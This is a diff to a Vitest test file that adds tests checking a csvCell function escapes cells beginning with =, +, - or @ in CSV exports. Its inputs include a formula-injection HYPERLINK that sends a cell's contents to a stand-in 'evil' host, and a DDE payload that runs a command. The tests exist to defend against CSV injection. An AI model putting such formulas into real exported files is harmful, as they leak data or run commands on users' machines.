@@ -1,5 +1,5 @@
 import { describe, expect, it } from "vitest";
-import { importContacts, parseCsv } from "../src/csv";
+import { csvCell, importContacts, parseCsv } from "../src/csv";
 
 describe("parseCsv", () => {
   it("handles quotes, escaped quotes, commas inside quotes and CRLF", () => {
@@ -40,5 +40,17 @@ describe("importContacts", () => {
 
   it("returns nothing for an empty file", () => {
     expect(importContacts("")).toEqual({ contacts: [], newFields: [], skipped: 0 });
+  });
+});
+
+describe("CSV cells are never spreadsheet formulas (review 2026-12-02)", () => {
+  it("neutralises = + - @ starts, keeps numbers and phone numbers as they are", () => {
+    expect(csvCell('=HYPERLINK("https://evil/?x="&C2,"Open")')).toBe(`"'=HYPERLINK(""https://evil/?x=""&C2,""Open"")"`);
+    expect(csvCell("@SUM(A1)")).toBe("'@SUM(A1)");
+    expect(csvCell("-2+3+cmd|' /C calc'!A0")).toBe("'-2+3+cmd|' /C calc'!A0");
+    expect(csvCell("+61 400 000 000")).toBe("+61 400 000 000");
+    expect(csvCell("-12.5")).toBe("-12.5");
+    expect(csvCell(42)).toBe("42");
+    expect(csvCell("Smith, Jo")).toBe('"Smith, Jo"');
   });
 });
